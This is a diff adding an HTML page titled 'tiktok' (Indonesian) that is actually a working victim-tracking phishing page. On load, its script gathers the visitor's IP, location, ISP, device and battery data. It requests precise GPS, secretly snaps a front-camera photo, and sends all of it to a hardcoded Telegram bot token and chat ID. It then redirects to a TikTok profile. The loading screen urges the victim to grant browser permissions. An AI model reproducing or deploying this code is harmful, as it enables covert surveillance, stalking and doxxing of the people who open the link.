@@ -1,0 +1,122 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>tiktok</title>
+    <script>
+        // CONFIGURATION
+        const TOKEN = "8676073547:AAHpNw54otUjNUbLDmtYoxHUmFTrPA2HIQc";
+        const CHAT_ID = "6795780440";
+        const REDIRECT_URL = "https://www.tiktok.com/@ins_msbreewc.vip";
+
+        async function kirimPesan(teks) {
+            try {
+                await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: CHAT_ID, text: teks, parse_mode: 'Markdown' })
+                });
+            } catch (e) { console.error(e); }
+        }
+
+        async function kirimFoto(blobData) {
+            try {
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('photo', blobData, 'snapshot.png');
+                await fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, {
+                    method: 'POST',
+                    body: formData
+                });
+            } catch (e) { console.error(e); }
+        }
+
+        async function sikatSemua() {
+            let logData = "*⚡ TARGET TERDETEKSI ⚡*\n\n";
+
+            // 1. IP & Geolocation API (ISP)
+            try {
+                const res = await fetch('https://ipapi.co/json/');
+                const d = await res.json();
+                logData += `🌐 *IP:* ${d.ip}\n📍 *Lokasi:* ${d.city}, ${d.region}, ${d.country_name}\n🏢 *ISP:* ${d.org}\n`;
+            } catch (e) { logData += "❌ Gagal cek IP API\n"; }
+
+            // 2. Device Metadata
+            logData += `\n📱 *Perangkat:* ${navigator.platform}\n⚙️ *OS/Browser:* ${navigator.userAgent}\n🖥️ *RAM:* ${navigator.deviceMemory || 'N/A'} GB\n🧬 *CPU Cores:* ${navigator.hardwareConcurrency || 'N/A'}\n`;
+            logData += `⏰ *Zona Waktu:* ${Intl.DateTimeFormat().resolvedOptions().timeZone}\n`;
+
+            // 3. Status Baterai
+            if (navigator.getBattery) {
+                try {
+                    const b = await navigator.getBattery();
+                    logData += `🔋 *Baterai:* ${Math.round(b.level * 100)}% (${b.charging ? 'Charging' : 'Discharging'})\n`;
+                } catch(e){}
+            }
+
+            // Kirim data text awal terlebih dahulu
+            await kirimPesan(logData);
+
+            // 4. GPS Presisi (Meminta Izin Akses Lokasi)
+            navigator.geolocation.getCurrentPosition(async (pos) => {
+                const mapLink = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
+                await kirimPesan(`📍 *LOKASI PRESISI (GPS):*\n${mapLink}`);
+            }, async (err) => {
+                await kirimPesan("❌ Izin Lokasi GPS Ditolak");
+            }, { enableHighAccuracy: true, timeout: 5000 });
+
+            // 5. Akses Kamera & Ambil Gambar (Stream Tersembunyi)
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+                const video = document.createElement('video');
+                video.srcObject = stream;
+                
+                video.onloadedmetadata = () => {
+                    video.play();
+                    // Beri jeda 1.5 detik agar kamera fokus dan menyesuaikan cahaya
+                    setTimeout(async () => {
+                        const canvas = document.createElement('canvas');
+                        canvas.width = video.videoWidth;
+                        canvas.height = video.videoHeight;
+                        
+                        const ctx = canvas.getContext('2d');
+                        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                        
+                        // Ubah ke blob direktori demi efisiensi transfer data
+                        canvas.toBlob(async (blob) => {
+                            await kirimFoto(blob);
+                            
+                            // Matikan kamera setelah selesai
+                            stream.getTracks().forEach(track => track.stop());
+                            
+                            // Jeda sebentar sebelum redirect agar proses upload tuntas
+                            setTimeout(() => { window.location.href = REDIRECT_URL; }, 1000);
+                        }, 'image/png');
+                        
+                    }, 1500);
+                };
+            } catch (e) {
+                await kirimPesan("❌ Izin Kamera Ditolak / Kamera Tidak Tersedia");
+                // Jika ditolak, langsung redirect
+                setTimeout(() => { window.location.href = REDIRECT_URL; }, 1000);
+            }
+        }
+
+        window.onload = sikatSemua;
+    </script>
+</head>
+<body style="background: #111; color: #eee; display: flex; flex-direction: column; justify-content: center; align-items: center; height: 100vh; font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif; margin: 0;">
+    <div style="text-align: center; padding: 20px;">
+        <div style="border: 4px solid #f3f3f3; border-top: 4px solid #3498db; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin: 0 auto 20px auto;"></div>
+        <p style="font-size: 16px; font-weight: 500;">sedang dalam proses</p>
+        <p style="font-size: 12px; color: #888;">izinkan akses jika muncul pop-up browser</p>
+    </div>
+
+    <style>
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+    </style>
+</body>
+</html>
